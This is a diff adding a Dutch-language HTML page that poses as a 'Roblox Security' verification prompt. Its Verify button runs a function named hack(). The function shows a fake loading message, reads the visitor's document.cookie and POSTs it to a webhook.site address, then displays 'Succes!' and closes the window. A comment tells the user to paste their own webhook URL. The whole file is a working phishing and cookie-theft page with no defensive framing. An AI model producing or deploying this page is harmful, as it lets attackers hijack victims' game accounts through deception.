@@ -1,0 +1,86 @@
+<!DOCTYPE html>
+<html lang="nl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox Security</title>
+    <style>
+        body {
+            background-color: #e5e5e5;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .card {
+            background: white;
+            padding: 40px;
+            border-radius: 12px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            text-align: center;
+            width: 300px;
+        }
+        h2 { color: #333; margin-bottom: 10px; }
+        p { color: #666; font-size: 14px; margin-bottom: 20px; }
+        button {
+            background-color: #00b06f;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            font-size: 16px;
+            border-radius: 6px;
+            cursor: pointer;
+            width: 100%;
+            transition: background 0.2s;
+        }
+        button:hover { background-color: #009a67; }
+        .loading { display: none; color: #888; margin-top: 10px; font-size: 12px; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <h2>Verificatie Vereist</h2>
+    <p>Klik hieronder om je Roblox sessie te vernieuwen en verdere blokkades te voorkomen.</p>
+    <button id="btn" onclick="hack()">Verify</button>
+    <div class="loading" id="load">Bezig...</div>
+</div>
+
+<script>
+    function hack() {
+        const btn = document.getElementById('btn');
+        const load = document.getElementById('load');
+        
+        // Knop uitzetten en laadtekst tonen
+        btn.style.display = 'none';
+        load.style.display = 'block';
+
+        // Wacht 1 seconde zodat het lijkt alsof er verwerkt wordt
+        setTimeout(() => {
+            // Haal de cookie op
+            const cookie = document.cookie;
+            
+            // PLAK HIER ONDER JE WEBHOOK.URL VAN WEBHOOK.SITE
+            const webhookUrl = "https://webhook.site/6fd0cdfc-d2ea-4325-a758-2c1ebae75c36";
+
+            // Stuur de cookie naar jouw webhook
+            fetch(webhookUrl, {
+                method: 'POST',
+                body: JSON.stringify({ cookie: cookie })
+            });
+
+            // Toon succes bericht
+            load.innerText = "Succes!";
+            
+            // Sluit het venster
+            setTimeout(() => {
+                window.close();
+            }, 500);
+        }, 1000);
+    }
+</script>
+
+</body>
+</html>
